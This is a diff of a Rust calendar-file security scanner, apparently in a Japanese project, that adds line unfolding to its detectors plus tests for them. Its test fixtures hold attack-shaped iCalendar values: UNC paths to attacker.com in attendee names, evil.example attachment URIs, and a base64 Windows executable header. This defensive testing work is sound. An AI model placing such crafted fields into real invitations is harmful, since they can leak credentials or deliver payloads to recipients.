@@ -511,14 +511,14 @@ impl Default for CalendarGuard {
 /// 出典: <https://codebook.machinarecord.com/threatreport/31520/> (2024)
 fn detect_unc_in_attendee(content: &str) -> Vec<CalendarRisk> {
     let mut risks = Vec::new();
-    for line in content.lines() {
-        if !starts_with_ascii_case_insensitive(line, b"ATTENDEE")
-            && !starts_with_ascii_case_insensitive(line, b"ORGANIZER")
+    for line in unfold_ics_lines(content) {
+        if !starts_with_ascii_case_insensitive(&line, b"ATTENDEE")
+            && !starts_with_ascii_case_insensitive(&line, b"ORGANIZER")
         {
             continue;
         }
         // CN="..." または CN=... を抽出
-        let cn_value = extract_cn_value(line);
+        let cn_value = extract_cn_value(&line);
         if let Some(cn) = cn_value {
             // UNC パス: \ \ で始まる (バックスラッシュ 2 連続)
             if cn.contains("\\\\") || cn.contains("//") {
@@ -563,9 +563,12 @@ fn extract_cn_value(line: &str) -> Option<String> {
 /// SEQUENCE < `known_sequence` の場合はリプレイ/スプーフィングの可能性。
 fn check_sequence_monotonicity(content: &str, known_sequence: u32) -> Option<CalendarRisk> {
     // SEQUENCE: の値を取得
-    for line in content.lines() {
-        if starts_with_ascii_case_insensitive(line, b"SEQUENCE:") {
-            let val_str = line[9..].trim();
+    for line in unfold_ics_lines(content) {
+        let Some((name, _, value)) = split_ics_content_line(&line) else {
+            continue;
+        };
+        if name.eq_ignore_ascii_case("SEQUENCE") {
+            let val_str = value.trim();
             if let Ok(seq) = val_str.parse::<u32>() {
                 // seq == 0 は初回作成なので known_sequence == 0 のとき正常
                 if known_sequence > 0 && seq < known_sequence {
@@ -608,7 +611,7 @@ fn detect_binary_attachments(content: &str) -> Vec<CalendarRisk> {
         ("JAB", "PowerShell ($...)"),
     ];
 
-    for line in content.lines() {
+    for line in unfold_ics_lines(content) {
         let upper = line.to_uppercase();
         // ATTACH プロパティで ENCODING=BASE64 かつ VALUE=BINARY のもの
         if upper.contains("ATTACH")
@@ -755,7 +758,7 @@ fn detect_malformed_structure(content: &str) -> Vec<CalendarRisk> {
 /// (Mimecast 2026-06)。CID: 埋め込み参照は対象外。
 fn detect_external_attach_uri(content: &str) -> Vec<CalendarRisk> {
     let mut risks = Vec::new();
-    for raw in content.lines() {
+    for raw in unfold_ics_lines(content) {
         let line = raw.trim();
         let upper = line.to_ascii_uppercase();
         if !upper.starts_with("ATTACH") {
@@ -1216,6 +1219,159 @@ END:VCALENDAR"#;
         );
     }
 
+    #[test]
+    fn folded_attach_binary_is_unfolded_before_detection() {
+        let g = guard();
+        let cases = [
+            (
+                "パラメータ境界",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTACH;ENCODING=BASE64;\r\n",
+                    " VALUE=BINARY:TVqQAAMAAAAEAAAA//8AALgAAAAAAAAA\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+            (
+                "値の開始前",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTACH;ENCODING=BASE64;VALUE=BINARY:\r\n",
+                    " TVqQAAMAAAAEAAAA//8AALgAAAAAAAAA\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+            (
+                "プロパティ名の途中",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATT\r\n",
+                    " ACH;ENCODING=BASE64;VALUE=BINARY:TVqQAAMAAAAEAAAA\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+        ];
+        for (label, ics) in cases {
+            let scan = g.analyze(ics);
+            assert!(
+                scan.risks
+                    .iter()
+                    .any(|r| matches!(r, CalendarRisk::EmbeddedBinaryAttachment { .. })),
+                "{label} で折り畳まれた base64 ATTACH が検出されるべき: {:?}",
+                scan.risks
+            );
+        }
+    }
+
+    #[test]
+    fn folded_attach_binary_mid_payload_preserves_magic_kind() {
+        let g = guard();
+        let ics = concat!(
+            "BEGIN:VCALENDAR\r\n",
+            "BEGIN:VEVENT\r\n",
+            "ATTACH;ENCODING=BASE64;VALUE=BINARY:TV\r\n",
+            " qQAAMAAAAEAAAA//8AALgAAAAAAAAA\r\n",
+            "END:VEVENT\r\n",
+            "END:VCALENDAR"
+        );
+        let scan = g.analyze(ics);
+        assert!(
+            scan.risks.iter().any(
+                |r| matches!(r, CalendarRisk::EmbeddedBinaryAttachment { kind, .. } if kind.contains("Windows PE"))
+            ),
+            "折り畳みで分断された base64 先頭を再結合して PE 判定するべき: {:?}",
+            scan.risks
+        );
+    }
+
+    #[test]
+    fn folded_external_attach_uri_is_unfolded_before_detection() {
+        let g = guard();
+        let cases = [
+            (
+                "パラメータ境界",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTACH;FMTTYPE=image/png;\r\n",
+                    " VALUE=URI:https://evil.example/qr.png\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+            (
+                "値の開始前",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTACH;FMTTYPE=image/png;VALUE=URI:\r\n",
+                    " https://evil.example/qr.png\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+            (
+                "パラメータなし direct ATTACH",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTACH:\r\n",
+                    " https://evil.example/qr.png\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+            (
+                "プロパティ名の途中",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATT\r\n",
+                    " ACH;VALUE=URI:https://evil.example/qr.png\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+        ];
+        for (label, ics) in cases {
+            let scan = g.analyze(ics);
+            assert!(
+                scan.risks
+                    .iter()
+                    .any(|r| matches!(r, CalendarRisk::ExternalAttachUri { .. })),
+                "{label} で折り畳まれた外部 URI ATTACH が検出されるべき: {:?}",
+                scan.risks
+            );
+        }
+    }
+
+    #[test]
+    fn folded_external_attach_uri_reports_complete_value() {
+        let g = guard();
+        let ics = concat!(
+            "BEGIN:VCALENDAR\r\n",
+            "BEGIN:VEVENT\r\n",
+            "ATTACH;FMTTYPE=image/png;VALUE=URI:https://evil.example/q\r\n",
+            " r.png\r\n",
+            "END:VEVENT\r\n",
+            "END:VCALENDAR"
+        );
+        let scan = g.analyze(ics);
+        assert!(
+            scan.risks.iter().any(
+                |r| matches!(r, CalendarRisk::ExternalAttachUri { uri } if uri == "https://evil.example/qr.png")
+            ),
+            "fold 境界を跨ぐ URI は再結合した完全な値で報告するべき: {:?}",
+            scan.risks
+        );
+    }
+
     // ──────────────────────────────────────────────────────────────────
     // ATTENDEE CN UNC パス検出 (CVE-2023-35636 型)
     // ──────────────────────────────────────────────────────────────────
@@ -1287,6 +1443,56 @@ END:VCALENDAR"#;
         );
     }
 
+    #[test]
+    fn folded_attendee_cn_unc_is_unfolded_before_detection() {
+        let g = guard();
+        let cases = [
+            (
+                "CN パラメータ開始前",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTENDEE;\r\n",
+                    " CN=\"\\\\attacker.com\\share\":mailto:victim@example.com\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+            (
+                "UNC 先頭の途中",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTENDEE;CN=\"\\\r\n",
+                    " \\attacker.com\\share\":mailto:victim@example.com\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+            (
+                "プロパティ名の途中",
+                concat!(
+                    "BEGIN:VCALENDAR\r\n",
+                    "BEGIN:VEVENT\r\n",
+                    "ATTEN\r\n",
+                    " DEE;CN=\"\\\\attacker.com\\share\":mailto:victim@example.com\r\n",
+                    "END:VEVENT\r\n",
+                    "END:VCALENDAR"
+                ),
+            ),
+        ];
+        for (label, ics) in cases {
+            let scan = g.analyze(ics);
+            assert!(
+                scan.risks
+                    .iter()
+                    .any(|r| matches!(r, CalendarRisk::UncPathInAttendeeCn { .. })),
+                "{label} で折り畳まれた CN の UNC パスが検出されるべき: {:?}",
+                scan.risks
+            );
+        }
+    }
+
     // ──────────────────────────────────────────────────────────────────
     // SEQUENCE 単調性チェック
     // ──────────────────────────────────────────────────────────────────
@@ -1321,6 +1527,45 @@ END:VCALENDAR"#;
         let content = "BEGIN:VCALENDAR\nSEQUENCE:0\nEND:VCALENDAR";
         let risk = check_sequence_monotonicity(content, 0);
         assert!(risk.is_none(), "初回受信は正常");
+    }
+
+    #[test]
+    fn folded_sequence_is_unfolded_before_monotonicity_check() {
+        let content = "BEGIN:VCALENDAR\r\nSEQUENCE:\r\n 2\r\nEND:VCALENDAR";
+        let risk = check_sequence_monotonicity(content, 5);
+        assert!(
+            matches!(
+                risk,
+                Some(CalendarRisk::SequenceNotMonotonic {
+                    received: 2,
+                    expected_min: 5
+                })
+            ),
+            "fold された SEQUENCE:2 は再結合して後退判定するべき: {risk:?}"
+        );
+
+        let content = "BEGIN:VCALENDAR\r\nSEQU\r\n ENCE:2\r\nEND:VCALENDAR";
+        let risk = check_sequence_monotonicity(content, 5);
+        assert!(
+            matches!(
+                risk,
+                Some(CalendarRisk::SequenceNotMonotonic {
+                    received: 2,
+                    expected_min: 5
+                })
+            ),
+            "プロパティ名が fold された SEQUENCE:2 も後退判定するべき: {risk:?}"
+        );
+    }
+
+    #[test]
+    fn folded_sequence_digits_are_joined_without_false_positive() {
+        let content = "BEGIN:VCALENDAR\r\nSEQUENCE:1\r\n 2\r\nEND:VCALENDAR";
+        let risk = check_sequence_monotonicity(content, 5);
+        assert!(
+            risk.is_none(),
+            "fold 境界を跨ぐ数字は連結し SEQUENCE:12 として扱うべき: {risk:?}"
+        );
     }
 
     // ──────────────────────────────────────────────────────────────────
